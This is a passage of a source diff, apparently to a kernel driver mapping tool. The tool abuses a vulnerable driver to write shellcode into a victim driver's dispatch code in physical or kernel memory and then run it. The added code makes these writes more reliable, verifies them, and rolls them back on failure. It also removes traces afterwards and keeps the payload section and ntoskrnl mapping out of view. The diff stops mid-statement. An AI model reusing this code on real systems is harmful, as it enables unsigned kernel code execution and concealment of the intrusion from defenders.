@@ -27,7 +27,7 @@
 * Query and display shellcode result.
 *
 */
-VOID KDUShowPayloadResult(
+NTSTATUS KDUShowPayloadResult(
     _In_ PKDU_CONTEXT Context,
     _In_ HANDLE SectionHandle,
     _In_ BOOL EventSignaled
@@ -67,17 +67,19 @@ VOID KDUShowPayloadResult(
     if (!NT_SUCCESS(ntStatus) || pvPayloadHead.Ref == NULL) {
         supPrintfEvent(kduEventError,
             "[!] Cannot map shellcode section, NTSTATUS (%lX)\r\n", ntStatus);
-        return;
+        return STATUS_UNSUCCESSFUL;
     }
 
     //
-    // IoStatus is at a version-independent offset.
+    // IoStatus and StageState are at version-independent offsets.
     //
     payloadStatus = pvPayloadHead.Version.v1->IoStatus.Status;
     payloadInformation = pvPayloadHead.Version.v1->IoStatus.Information;
 
     supPrintfEvent(kduEventInformation,
-        "[~] Shellcode result: NTSTATUS (0x%lX)\r\n", (ULONG)payloadStatus);
+        "[~] Shellcode result: NTSTATUS (0x%lX), stage %lu\r\n",
+        (ULONG)payloadStatus,
+        (ULONG)pvPayloadHead.Version.v1->StageState);
 
     switch (Context->ShellVersion) {
 
@@ -113,6 +115,8 @@ VOID KDUShowPayloadResult(
     }
 
     NtUnmapViewOfSection(NtCurrentProcess(), pvPayloadHead.Ref);
+
+    return payloadStatus;
 }
 
 /*
@@ -198,20 +202,12 @@ BOOL KDUStorePayloadInSection(
     BOOL bSuccess = FALSE;
     NTSTATUS ntStatus = STATUS_UNSUCCESSFUL;
     HANDLE sectionHandle = NULL;
-    PACL defaultAcl = NULL;
     PVOID pvSharedSection = NULL, dataPtr = NULL;
 
     PIMAGE_NT_HEADERS ntHeader;
 
     SIZE_T allocHeadSize = 0;
     ULONG allocImageSize = 0;
-
-    UNICODE_STRING uStr;
-    OBJECT_ATTRIBUTES objAttr;
-    PSECURITY_DESCRIPTOR sectionSD = NULL;
-
-    UUID secUuid;
-    WCHAR szName[100];
 
     union {
         union {
@@ -258,24 +254,14 @@ BOOL KDUStorePayloadInSection(
             break;
         }
 
-        //
-        // Create SD for section.
-        //
-        ntStatus = supCreateSystemAdminAccessSD(&sectionSD, &defaultAcl);
-        if (!NT_SUCCESS(ntStatus)) {
-            supShowHardError("[!] Error, shared section SD not allocated", ntStatus);
-            break;
-        }
-
-        //
-        // Create UUID.
-        //
-        if (RPC_S_OK != UuidCreate(&secUuid)) {
-            supShowWin32Error("[!] Cannot allocate shared section UUID", GetLastError());
-            break;
-        }
-
         ntHeader = RtlImageNtHeader(ImageBase);
+        if (ntHeader == NULL) {
+
+            supPrintfEvent(kduEventError,
+                "[!] Input image has no valid NT headers, abort\r\n");
+
+            break;
+        }
 
         //
         // Resolve import (ntoskrnl only).
@@ -300,33 +286,19 @@ BOOL KDUStorePayloadInSection(
         }
 
         //
-        // Create shared section.
+        // Create an unnamed shared section. The handle is handed to the stager
+        // through the shellcode structure, so a name would only make the
+        // section enumerable and writable by any administrator.
         //
-        RtlSecureZeroMemory(szName, sizeof(szName));
-        StringCchPrintf(szName, RTL_NUMBER_OF(szName),
-            L"\\BaseNamedObjects\\{%08X-%04X-%04X-%02X%02X-%02X%02X%02X%02X%02X%02X}",
-            secUuid.Data1, secUuid.Data2, secUuid.Data3,
-            secUuid.Data4[0],
-            secUuid.Data4[1],
-            secUuid.Data4[2],
-            secUuid.Data4[3],
-            secUuid.Data4[4],
-            secUuid.Data4[5],
-            secUuid.Data4[6],
-            secUuid.Data4[7]);
-
-        RtlInitUnicodeString(&uStr, szName);
-        InitializeObjectAttributes(&objAttr, &uStr, OBJ_CASE_INSENSITIVE, NULL, sectionSD);
-
         LARGE_INTEGER liSectionSize;
-        SIZE_T viewSize = ALIGN_UP_BY(isz + cbPayloadHead, PAGE_SIZE);
+        SIZE_T viewSize = ALIGN_UP_BY((SIZE_T)isz + cbPayloadHead, PAGE_SIZE);
 
         liSectionSize.QuadPart = viewSize;
         *ViewSize = viewSize;
 
         ntStatus = NtCreateSection(&sectionHandle,
             SECTION_ALL_ACCESS,
-            &objAttr,
+            NULL,
             &liSectionSize,
             PAGE_READWRITE,
             SEC_COMMIT,
@@ -378,6 +350,11 @@ BOOL KDUStorePayloadInSection(
                 //
                 pvPayloadHead.Version.v1->IoStatus.Status = STATUS_UNSUCCESSFUL;
 
+                //
+                // Execution stage, version independent offset, too.
+                //
+                pvPayloadHead.Version.v1->StageState = KDU_STAGE_INIT;
+
                 if (!ScStoreVersionSpecificData(Context, pvPayloadHead.Ref)) {
 
                     supPrintfEvent(kduEventError,
@@ -413,12 +390,10 @@ BOOL KDUStorePayloadInSection(
         RtlSecureZeroMemory(dataPtr, allocImageSize);
         supHeapFree(dataPtr);
     }
-    if (sectionSD) supHeapFree(sectionSD);
     if (pvPayloadHead.Ref) {
         RtlSecureZeroMemory(pvPayloadHead.Ref, allocHeadSize);
         supHeapFree(pvPayloadHead.Ref);
     }
-    if (defaultAcl) supHeapFree(defaultAcl);
 
     if (bSuccess == FALSE) {
 
@@ -538,9 +513,55 @@ PVOID KDUSetupShellCode(
 
     } while (FALSE);
 
+    //
+    // The user mode ntoskrnl mapping is only required to resolve imports. Drop
+    // it as soon as the shellcode is built so it does not stay in the module
+    // list of this process.
+    //
+    if (KernelImage) {
+        LdrUnloadDll((PVOID)KernelImage);
+        Context->NtOsMappedBase = 0;
+    }
+
     FUNCTION_LEAVE_MSG(__FUNCTION__);
 
     return pvShellCode;
+}
+
+/*
+* KDUpAddPatchRecord
+*
+* Purpose:
+*
+* Archive the original bytes of a region that is about to be overwritten in
+* physical memory, so it can be restored later.
+*
+*/
+static BOOL KDUpAddPatchRecord(
+    _In_ PKDU_PHYSMEM_ENUM_PARAMS Params,
+    _In_ ULONG_PTR Address,
+    _In_ const BYTE* Original,
+    _In_ ULONG Length)
+{
+    PKDU_PATCH_RECORD record;
+
+    if (Params->PatchRecords == NULL || Original == NULL)
+        return FALSE;
+
+    if (Length == 0 || Length > PAGE_SIZE)
+        return FALSE;
+
+    if (Params->ccPatchRecords >= KDU_PATCH_RECORD_MAX)
+        return FALSE;
+
+    record = &Params->PatchRecords[Params->ccPatchRecords];
+    record->Address = Address;
+    record->Length = Length;
+    RtlCopyMemory(record->Original, Original, Length);
+
+    Params->ccPatchRecords += 1;
+
+    return TRUE;
 }
 
 /*
@@ -550,12 +571,15 @@ PVOID KDUSetupShellCode(
 *
 * Patch dispatch pages in physical memory.
 *
+* Every overwritten region is archived first and verified by a read back. Any
+* failure stops the enumeration; the caller then restores the archived bytes.
+*
 */
 BOOL WINAPI KDUPagePatchCallback(
     _In_ ULONG_PTR Address,
     _In_ PVOID UserContext)
 {
-    BOOL bIoResult;
+    BOOL bIoResult, bWriteResult;
     PKDU_PHYSMEM_ENUM_PARAMS Params = (PKDU_PHYSMEM_ENUM_PARAMS)UserContext;
 
     provReadPhysicalMemory ReadPhysicalMemory = Params->ReadPhysicalMemory;
@@ -568,6 +592,13 @@ BOOL WINAPI KDUPagePatchCallback(
     ULONG dispatchPageOffset = Params->DispatchHandlerPageOffset;
 
     BYTE buffer[PAGE_SIZE];
+    BYTE check[5];
+
+    //
+    // A previous match already failed: stop scanning further ranges.
+    //
+    if (Params->bPatchFailed)
+        return TRUE;
 
     //
     // Signature must fit inside the page buffer.
@@ -577,75 +608,322 @@ BOOL WINAPI KDUPagePatchCallback(
 
     RtlSecureZeroMemory(&buffer, sizeof(buffer));
 
-    if (ReadPhysicalMemory(Params->DeviceHandle,
+    if (!ReadPhysicalMemory(Params->DeviceHandle,
         Address,
         &buffer,
         PAGE_SIZE))
     {
-        if (signatureSize == RtlCompareMemory(dispatchSignature,
+        return FALSE;
+    }
+
+    if (signatureSize != RtlCompareMemory(dispatchSignature,
+        RtlOffsetToPointer(buffer, dispatchPageOffset),
+        signatureSize))
+    {
+        return FALSE;
+    }
+
+    printf_s("\t-> Found page with code at address 0x%llX\r\n", Address);
+    Params->ccPagesFound += 1;
+
+    //
+    // Too many matches means the signature is not specific enough. Stop and
+    // let the caller roll back what was already written instead of damaging
+    // unrelated pages.
+    //
+    if (Params->ccPagesFound > KDU_PATCH_MAX_PAGES) {
+
+        supPrintfEvent(kduEventError,
+            "[!] Signature matched more than %lu pages, aborting\r\n",
+            (ULONG)KDU_PATCH_MAX_PAGES);
+
+        Params->bPatchFailed = TRUE;
+        return TRUE;
+    }
+
+    bWriteResult = FALSE;
+
+    if ((SIZE_T)dispatchPageOffset + (SIZE_T)Params->cbPayload > PAGE_SIZE) {
+
+        unsigned char jmpcode[] = { 0xe9, 0x0, 0x0, 0x0, 0x0 };
+
+        //
+        // A 5-byte jump that itself crosses a page boundary cannot be written
+        // reliably, skip this page.
+        //
+        if ((SIZE_T)dispatchPageOffset + sizeof(jmpcode) > PAGE_SIZE) {
+
+            supPrintfEvent(kduEventWarning,
+                "[~] Dispatch at 0x%llX is too close to the page end, skipping\r\n",
+                Address + dispatchPageOffset);
+
+            return FALSE;
+        }
+
+        *(PULONG)&jmpcode[1] = Params->JmpAddress;
+
+        printf_s("\t--> Setting jump[%lX][%lX] at address 0x%llX\r\n",
+            jmpcode[0],
+            *(PULONG)&jmpcode[1],
+            Address + dispatchPageOffset);
+
+        //
+        // Archive the exact regions before writing: the jump and the payload
+        // area at the page head (the dispatch itself is in the upper half).
+        //
+        if (!KDUpAddPatchRecord(Params,
+            Address + dispatchPageOffset,
             RtlOffsetToPointer(buffer, dispatchPageOffset),
-            signatureSize))
+            sizeof(jmpcode)) ||
+            !KDUpAddPatchRecord(Params,
+                Address,
+                buffer,
+                Params->cbPayload))
         {
-            printf_s("\t-> Found page with code at address 0x%llX\r\n", Address);
-            Params->ccPagesFound += 1;
+            supPrintfEvent(kduEventError,
+                "[!] Cannot archive physical page 0x%llX, aborting\r\n", Address);
 
-            if ((SIZE_T)dispatchPageOffset + (SIZE_T)Params->cbPayload > PAGE_SIZE) {
+            Params->bPatchFailed = TRUE;
+            return TRUE;
+        }
 
-                unsigned char jmpcode[] = { 0xe9, 0x0, 0x0, 0x0, 0x0 };
+        targetAddress = Address + dispatchPageOffset;
 
-                *(PULONG)&jmpcode[1] = Params->JmpAddress;
+        bIoResult = WritePhysicalMemory(Params->DeviceHandle,
+            targetAddress,
+            jmpcode,
+            sizeof(jmpcode));
 
-                printf_s("\t--> Setting jump[%lX][%lX] at address 0x%llX\r\n",
-                    jmpcode[0],
-                    *(PULONG)&jmpcode[1],
-                    Address + dispatchPageOffset);
+        if (bIoResult) {
 
-                targetAddress = Address + dispatchPageOffset;
+            bIoResult = ReadPhysicalMemory(Params->DeviceHandle,
+                targetAddress,
+                check,
+                sizeof(check)) &&
+                (RtlCompareMemory(check, jmpcode, sizeof(check)) == sizeof(check));
 
-                bIoResult = WritePhysicalMemory(Params->DeviceHandle,
-                    targetAddress,
-                    jmpcode,
-                    sizeof(jmpcode));
+            if (bIoResult) {
 
-                if (bIoResult) {
+                printf_s("\t--> Memory has been modified at address 0x%llX\r\n", targetAddress);
+                printf_s("\t--> Overwriting page at address 0x%llX\r\n", Address);
 
-                    printf_s("\t--> Memory has been modified at address 0x%llX\r\n", Address + dispatchPageOffset);
-                    printf_s("\t--> Overwriting page at address 0x%llX\r\n", Address);
-
-                    targetAddress = Address;
-
-                    bIoResult = WritePhysicalMemory(Params->DeviceHandle,
-                        targetAddress,
-                        Params->pvPayload,
-                        Params->cbPayload);
-
-                }
-
-            }
-            else {
-
-                targetAddress = Address + dispatchPageOffset;
+                targetAddress = Address;
 
                 bIoResult = WritePhysicalMemory(Params->DeviceHandle,
                     targetAddress,
                     Params->pvPayload,
                     Params->cbPayload);
 
-            }
+                if (bIoResult) {
 
-            if (bIoResult) {
-                Params->ccPagesModified += 1;
-                printf_s("\t--> Memory has been modified at address 0x%llX\r\n", targetAddress);
+                    PVOID verifyBuffer = supHeapAlloc(Params->cbPayload);
+                    if (verifyBuffer) {
+
+                        bIoResult = ReadPhysicalMemory(Params->DeviceHandle,
+                            targetAddress,
+                            verifyBuffer,
+                            Params->cbPayload) &&
+                            (RtlCompareMemory(verifyBuffer,
+                                Params->pvPayload,
+                                Params->cbPayload) == Params->cbPayload);
+
+                        supHeapFree(verifyBuffer);
+                    }
+                    else {
+                        bIoResult = FALSE;
+                    }
+                }
+            }
+        }
+
+        bWriteResult = bIoResult;
+
+    }
+    else {
+
+        targetAddress = Address + dispatchPageOffset;
+
+        if (!KDUpAddPatchRecord(Params,
+            targetAddress,
+            RtlOffsetToPointer(buffer, dispatchPageOffset),
+            Params->cbPayload))
+        {
+            supPrintfEvent(kduEventError,
+                "[!] Cannot archive physical page 0x%llX, aborting\r\n", Address);
+
+            Params->bPatchFailed = TRUE;
+            return TRUE;
+        }
+
+        bIoResult = WritePhysicalMemory(Params->DeviceHandle,
+            targetAddress,
+            Params->pvPayload,
+            Params->cbPayload);
+
+        if (bIoResult) {
+
+            PVOID verifyBuffer = supHeapAlloc(Params->cbPayload);
+            if (verifyBuffer) {
+
+                bIoResult = ReadPhysicalMemory(Params->DeviceHandle,
+                    targetAddress,
+                    verifyBuffer,
+                    Params->cbPayload) &&
+                    (RtlCompareMemory(verifyBuffer,
+                        Params->pvPayload,
+                        Params->cbPayload) == Params->cbPayload);
+
+                supHeapFree(verifyBuffer);
             }
             else {
-                supPrintfEvent(kduEventError,
-                    "Could not modify memory at address 0x%llX\r\n", targetAddress);
+                bIoResult = FALSE;
             }
-
         }
+
+        bWriteResult = bIoResult;
+    }
+
+    if (bWriteResult) {
+
+        Params->ccPagesModified += 1;
+        printf_s("\t--> Memory has been modified at address 0x%llX\r\n", targetAddress);
+
+    }
+    else {
+
+        supPrintfEvent(kduEventError,
+            "Could not modify memory at address 0x%llX\r\n", targetAddress);
+
+        //
+        // Stop immediately, the caller will restore archived bytes.
+        //
+        Params->bPatchFailed = TRUE;
+        return TRUE;
     }
 
     return FALSE;
+}
+
+/*
+* KDURollbackPhysPatches
+*
+* Purpose:
+*
+* Restore, in reverse order, every region archived by KDUPagePatchCallback.
+*
+*/
+VOID KDURollbackPhysPatches(
+    _In_ PKDU_PHYSMEM_ENUM_PARAMS Params)
+{
+    SIZE_T i;
+    BOOL restored = TRUE;
+
+    if (Params->PatchRecords == NULL)
+        return;
+
+    for (i = Params->ccPatchRecords; i > 0; --i) {
+
+        PKDU_PATCH_RECORD record = &Params->PatchRecords[i - 1];
+
+        if (!Params->WritePhysicalMemory(Params->DeviceHandle,
+            record->Address,
+            record->Original,
+            record->Length))
+        {
+            restored = FALSE;
+        }
+    }
+
+    if (Params->ccPatchRecords > 0) {
+
+        printf_s(restored ? "[+] Victim physical pages restored\r\n"
+            : "[!] Could not restore victim physical pages\r\n");
+    }
+
+    Params->ccPatchRecords = 0;
+}
+
+/*
+* KDUpPhysPatchesAlloc
+*
+* Purpose:
+*
+* Allocate the archive used to roll physical memory writes back.
+*
+*/
+BOOL KDUpPhysPatchesAlloc(
+    _In_ PKDU_PHYSMEM_ENUM_PARAMS Params)
+{
+    Params->PatchRecords = (PKDU_PATCH_RECORD)supHeapAlloc(
+        sizeof(KDU_PATCH_RECORD) * KDU_PATCH_RECORD_MAX);
+
+    Params->ccPatchRecords = 0;
+    Params->bPatchFailed = FALSE;
+
+    return (Params->PatchRecords != NULL);
+}
+
+/*
+* KDUpPhysPatchesFree
+*
+* Purpose:
+*
+* Release the archive.
+*
+*/
+VOID KDUpPhysPatchesFree(
+    _In_ PKDU_PHYSMEM_ENUM_PARAMS Params)
+{
+    if (Params->PatchRecords) {
+        RtlSecureZeroMemory(Params->PatchRecords,
+            sizeof(KDU_PATCH_RECORD) * KDU_PATCH_RECORD_MAX);
+        supHeapFree(Params->PatchRecords);
+        Params->PatchRecords = NULL;
+    }
+
+    Params->ccPatchRecords = 0;
+}
+
+/*
+* KDUReadPayloadStageState
+*
+* Purpose:
+*
+* Read the stager execution stage from the payload section.
+*
+*/
+BOOL KDUReadPayloadStageState(
+    _In_ HANDLE SectionHandle,
+    _Out_ PULONG StageState)
+{
+    NTSTATUS ntStatus;
+    SIZE_T viewSize = PAGE_SIZE;
+    PVOID view = NULL;
+
+    if (StageState == NULL)
+        return FALSE;
+
+    *StageState = KDU_STAGE_INIT;
+
+    ntStatus = NtMapViewOfSection(SectionHandle,
+        NtCurrentProcess(),
+        &view,
+        0,
+        PAGE_SIZE,
+        NULL,
+        &viewSize,
+        ViewUnmap,
+        0,
+        PAGE_READONLY);
+
+    if (!NT_SUCCESS(ntStatus) || view == NULL)
+        return FALSE;
+
+    *StageState = ((PPAYLOAD_HEADER_V1)view)->StageState;
+
+    NtUnmapViewOfSection(NtCurrentProcess(), view);
+
+    return TRUE;
 }
 
 /*
@@ -738,6 +1016,8 @@ BOOL KDUpMapDriverPhysicalTranslate(
     ULONG_PTR stagerAddress = TargetAddress;
     BOOL entryIsJmp = FALSE;
     BOOL wroteStager = FALSE, wroteEntry = FALSE;
+    BOOL bKeepPatch = FALSE;
+    ULONG stageState = KDU_STAGE_INIT;
 
     //
     // If the shellcode would cross a page at the dispatch, park it at the head of that
@@ -753,6 +1033,18 @@ BOOL KDUpMapDriverPhysicalTranslate(
     //
     BYTE jmpcode[5] = { 0xE9, 0, 0, 0, 0 };
     *(LONG*)&jmpcode[1] = (LONG)(stagerAddress - TargetAddress - 5);
+
+    //
+    // The 5-byte jump must fit inside the dispatch page.
+    //
+    if (entryIsJmp &&
+        ((SIZE_T)VictimImageInformation->DispatchPageOffset + sizeof(jmpcode)) > PAGE_SIZE)
+    {
+        supPrintfEvent(kduEventError,
+            "[!] Dispatch too close to the page end, abort\r\n");
+
+        return FALSE;
+    }
 
     //
     // Archive exactly the regions that will be written.
@@ -858,21 +1150,51 @@ BOOL KDUpMapDriverPhysicalTranslate(
 
         printf_s("[+] Executing shellcode\r\n");
         VpExecutePayload(victimProv, &victimDeviceHandle);
-        if (victimDeviceHandle == NULL)
-            supPrintfEvent(kduEventError, "[!] Victim device open failed, stager never invoked\r\n");
 
-        if (WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS) != WAIT_OBJECT_0) {
+        if (victimDeviceHandle == NULL) {
 
             supPrintfEvent(kduEventError,
-                "[!] Shellcode did not trigger the event within %lu ms.\r\n", (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
-            printf_s("[!] Payload result as left by the shellcode:\r\n");
+                "[!] Victim device open failed, stager never invoked\r\n");
 
         }
         else {
-            bSuccess = TRUE;
+
+            if (WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS) != WAIT_OBJECT_0) {
+
+                supPrintfEvent(kduEventError,
+                    "[!] Shellcode did not trigger the event within %lu ms.\r\n",
+                    (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
+
+                //
+                // Restoring the code the stager is executing would corrupt the
+                // instruction stream. Only restore when it provably finished.
+                //
+                if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                    stageState == KDU_STAGE_DONE)
+                {
+                    supPrintfEvent(kduEventWarning,
+                        "[~] Stager finished without signalling, restoring victim bytes\r\n");
+                }
+                else {
+                    bKeepPatch = TRUE;
+                    supPrintfEvent(kduEventWarning,
+                        "[~] Stager may be executing, leaving the patch in place\r\n");
+                }
+
+            }
+            else {
+                bSuccess = TRUE;
+            }
         }
 
-        KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
+        {
+            NTSTATUS payloadStatus;
+
+            payloadStatus = KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
+
+            if (bSuccess && payloadStatus == STATUS_INVALID_PARAMETER)
+                bSuccess = FALSE;
+        }
 
 
     } while (FALSE);
@@ -880,8 +1202,29 @@ BOOL KDUpMapDriverPhysicalTranslate(
     //
     // Restore only what was written.
     //
-    if (!bSuccess) {
-        if (wroteStager || wroteEntry) {
+    if (wroteStager || wroteEntry) {
+
+        BOOL bRestore = FALSE;
+
+        if (bSuccess) {
+
+            //
+            // The stager reported completion, remove the traces after a short
+            // delay so it can run past its own tail first.
+            //
+            if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                stageState == KDU_STAGE_DONE)
+            {
+                Sleep(250);
+                bRestore = TRUE;
+            }
+
+        }
+        else if (!bKeepPatch) {
+            bRestore = TRUE;
+        }
+
+        if (bRestore) {
 
             BOOL restored = TRUE;
 
@@ -904,7 +1247,11 @@ BOOL KDUpMapDriverPhysicalTranslate(
                     ScSize);
             }
 
-            printf_s(restored ? "[+] Victim bytes restored after failure\r\n" : "[!] Could not restore victim bytes, expect instability\r\n");
+            printf_s(restored ? "[+] Victim bytes restored\r\n"
+                : "[!] Could not restore victim bytes, expect instability\r\n");
+        }
+        else {
+            printf_s("[!] Victim bytes intentionally left patched\r\n");
         }
     }
 
@@ -942,6 +1289,8 @@ BOOL KDUpMapDriverPhysicalBruteForce(
 )
 {
     BOOL bSuccess = FALSE;
+    BOOL bKeepPatch = FALSE;
+    ULONG stageState = KDU_STAGE_INIT;
     KDU_VICTIM_PROVIDER* victimProv = Context->Victim;
     HANDLE victimDeviceHandle = NULL;
 
@@ -950,6 +1299,17 @@ BOOL KDUpMapDriverPhysicalBruteForce(
     EnumParams->ccPagesModified = 0;
     EnumParams->pvPayload = ScBuffer;
     EnumParams->cbPayload = ScSize;
+
+    //
+    // Archive is required to be able to undo the physical writes.
+    //
+    if (!KDUpPhysPatchesAlloc(EnumParams)) {
+
+        supPrintfEvent(kduEventError,
+            "[!] Cannot allocate physical patch archive, abort\r\n");
+
+        return FALSE;
+    }
 
     supPrintfEvent(kduEventInformation,
         "[+] Looking for %ws driver dispatch memory pages, please wait\r\n", victimProv->Name);
@@ -960,29 +1320,94 @@ BOOL KDUpMapDriverPhysicalBruteForce(
             EnumParams->ccPagesFound,
             EnumParams->ccPagesModified);
 
-        //
-        // Execute shellcode.
-        //
-        printf_s("[+] Executing shellcode\r\n");
-        VpExecutePayload(victimProv, &victimDeviceHandle);
+        if (EnumParams->bPatchFailed || EnumParams->ccPagesModified == 0) {
 
-        //
-        // Wait for the shellcode to trigger the event
-        //
-        if (WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS) != WAIT_OBJECT_0) {
-            supPrintfEvent(kduEventError,
-                "[!] Shellcode did not trigger the event within %lu ms.\r\n", (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
+            if (EnumParams->bPatchFailed)
+                supPrintfEvent(kduEventError,
+                    "[!] Physical write failed or signature too generic, rolling back\r\n");
+            else
+                supPrintfEvent(kduEventError,
+                    "[!] Victim dispatch page was not found\r\n");
+
+            KDURollbackPhysPatches(EnumParams);
+
         }
-        else
-        {
-            bSuccess = TRUE;
+        else {
+
+            //
+            // Execute shellcode.
+            //
+            printf_s("[+] Executing shellcode\r\n");
+            VpExecutePayload(victimProv, &victimDeviceHandle);
+
+            if (victimDeviceHandle == NULL) {
+
+                supPrintfEvent(kduEventError,
+                    "[!] Victim device open failed, stager never invoked\r\n");
+
+            }
+            else {
+
+                if (WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS) != WAIT_OBJECT_0) {
+
+                    supPrintfEvent(kduEventError,
+                        "[!] Shellcode did not trigger the event within %lu ms.\r\n",
+                        (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
+
+                    //
+                    // Only roll back when the stager provably never ran. A
+                    // successful device open already delivered IRP_MJ_CREATE
+                    // to the patched dispatch, so restore is unsafe then.
+                    //
+                    if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                        stageState == KDU_STAGE_DONE)
+                    {
+                        supPrintfEvent(kduEventWarning,
+                            "[~] Stager finished without signalling, restoring pages\r\n");
+                    }
+                    else {
+                        bKeepPatch = TRUE;
+                        supPrintfEvent(kduEventWarning,
+                            "[~] Stager may be executing, leaving patched pages in place\r\n");
+                    }
+
+                }
+                else {
+                    bSuccess = TRUE;
+                }
+            }
+
+            {
+                NTSTATUS payloadStatus;
+
+                payloadStatus = KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
+
+                if (bSuccess && payloadStatus == STATUS_INVALID_PARAMETER)
+                    bSuccess = FALSE;
+            }
+
+            if (bSuccess) {
+
+                //
+                // The stager reported completion, remove the traces. A short
+                // delay lets the stager run past its own tail before the code
+                // it is executing is restored.
+                //
+                if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                    stageState == KDU_STAGE_DONE)
+                {
+                    Sleep(250);
+                    KDURollbackPhysPatches(EnumParams);
+                }
+            }
+            else if (!bKeepPatch) {
+                KDURollbackPhysPatches(EnumParams);
+            }
         }
-
-        KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
-
     }
     else {
         supPrintfEvent(kduEventError, "[!] Failed to enumerate physical memory.\r\n");
+        KDURollbackPhysPatches(EnumParams);
     }
 
     //
@@ -992,6 +1417,8 @@ BOOL KDUpMapDriverPhysicalBruteForce(
         NtClose(victimDeviceHandle);
         victimDeviceHandle = NULL;
     }
+
+    KDUpPhysPatchesFree(EnumParams);
 
     return bSuccess;
 }
@@ -1015,6 +1442,8 @@ BOOL KDUpMapDriverDirectVM(
 )
 {
     BOOL bSuccess = FALSE;
+    BOOL bKeepPatch = FALSE;
+    ULONG stageState = KDU_STAGE_INIT;
 
     BOOL usingCave = (StagerAddress != TargetAddress);
     BOOL wroteStager = FALSE, wroteEntryJmp = FALSE;
@@ -1143,49 +1572,112 @@ BOOL KDUpMapDriverDirectVM(
         printf_s("[+] Executing shellcode\r\n");
         VpExecutePayload(victimProv, &victimDeviceHandle);
 
-        if (victimDeviceHandle == NULL)
-            supPrintfEvent(kduEventError, "[!] Victim device open failed, stager never invoked\r\n");
+        if (victimDeviceHandle == NULL) {
 
-        if (WAIT_OBJECT_0 != WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS)) {
             supPrintfEvent(kduEventError,
-                "[!] Shellcode did not trigger the event within %lu ms.\r\n", (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
-            printf_s("[!] Payload result as left by the shellcode:\r\n");
+                "[!] Victim device open failed, stager never invoked\r\n");
+
         }
         else {
-            bSuccess = TRUE;
+
+            if (WAIT_OBJECT_0 != WaitForSingleObject(ReadyEventHandle, KDU_SHELLCODE_TIMEOUT_MS)) {
+
+                supPrintfEvent(kduEventError,
+                    "[!] Shellcode did not trigger the event within %lu ms.\r\n",
+                    (ULONG)KDU_SHELLCODE_TIMEOUT_MS);
+
+                //
+                // Restoring the code the stager is executing would corrupt the
+                // instruction stream. Only restore when it provably finished.
+                //
+                if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                    stageState == KDU_STAGE_DONE)
+                {
+                    supPrintfEvent(kduEventWarning,
+                        "[~] Stager finished without signalling, restoring victim bytes\r\n");
+                }
+                else {
+                    bKeepPatch = TRUE;
+                    supPrintfEvent(kduEventWarning,
+                        "[~] Stager may be executing, leaving the patch in place\r\n");
+                }
+
+            }
+            else {
+                bSuccess = TRUE;
+            }
         }
 
-        KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
+        {
+            NTSTATUS payloadStatus;
+
+            payloadStatus = KDUShowPayloadResult(Context, ScSectionHandle, bSuccess);
+
+            //
+            // A validation failure inside the stager must not be reported as a
+            // successful mapping.
+            //
+            if (bSuccess && payloadStatus == STATUS_INVALID_PARAMETER)
+                bSuccess = FALSE;
+        }
 
     } while (FALSE);
 
     //
     // Restore only bytes actually written, at their exact granularity.
     //
-    if (!bSuccess && (wroteStager || wroteEntryJmp)) {
+    if (wroteStager || wroteEntryJmp) {
 
-        BOOL restored = TRUE;
-        if (wroteEntryJmp && haveEntryJmp) {
-            restored &= WriteKernelVM(Context->DeviceHandle,
-                TargetAddress,
-                originalEntryJmp,
-                sizeof(originalEntryJmp));
+        BOOL bRestore = FALSE;
+
+        if (bSuccess) {
+
+            //
+            // The stager reported completion, remove the traces. A short delay
+            // keeps the stager from running past its own tail after the code it
+            // executes has been restored.
+            //
+            if (KDUReadPayloadStageState(ScSectionHandle, &stageState) &&
+                stageState == KDU_STAGE_DONE)
+            {
+                Sleep(250);
+                bRestore = TRUE;
+            }
+
         }
-        if (usingCave && wroteStager && haveStager) {
-            restored &= WriteKernelVM(Context->DeviceHandle,
-                StagerAddress,
-                originalStager,
-                ScSize);
-        }
-        if (!usingCave && wroteStager && haveEntry) {
-            restored &= WriteKernelVM(Context->DeviceHandle,
-                TargetAddress,
-                originalEntry,
-                ScSize);
+        else if (!bKeepPatch) {
+            bRestore = TRUE;
         }
 
-        printf_s(restored ? "[+] Victim bytes restored after failure\r\n"
-            : "[!] Could not restore victim bytes, expect instability\r\n");
+        if (bRestore) {
+
+            BOOL restored = TRUE;
+
+            if (wroteEntryJmp && haveEntryJmp) {
+                restored &= WriteKernelVM(Context->DeviceHandle,
+                    TargetAddress,
+                    originalEntryJmp,
+                    sizeof(originalEntryJmp));
+            }
+            if (usingCave && wroteStager && haveStager) {
+                restored &= WriteKernelVM(Context->DeviceHandle,
+                    StagerAddress,
+                    originalStager,
+                    ScSize);
+            }
+            if (!usingCave && wroteStager && haveEntry) {
+                restored &= WriteKernelVM(Context->DeviceHandle,
+                    TargetAddress,
+                    originalEntry,
+                    ScSize);
+            }
+
+            printf_s(restored ? "[+] Victim bytes restored\r\n"
+                : "[!] Could not restore victim bytes, expect instability\r\n");
+        }
+        else {
+            printf_s("[!] Victim bytes intentionally left patched\r\n");
+        }
     }
 
     if (originalStager)
@@ -1229,6 +1721,18 @@ BOOL KDUMapDriver(
 
     FUNCTION_ENTER_MSG(__FUNCTION__);
 
+#ifdef _DEBUG
+    //
+    // Debug builds compile the stager against a test import table and run it
+    // once in user mode. Injecting that into the kernel always bugchecks, so
+    // refuse to map anything.
+    //
+    supPrintfEvent(kduEventError,
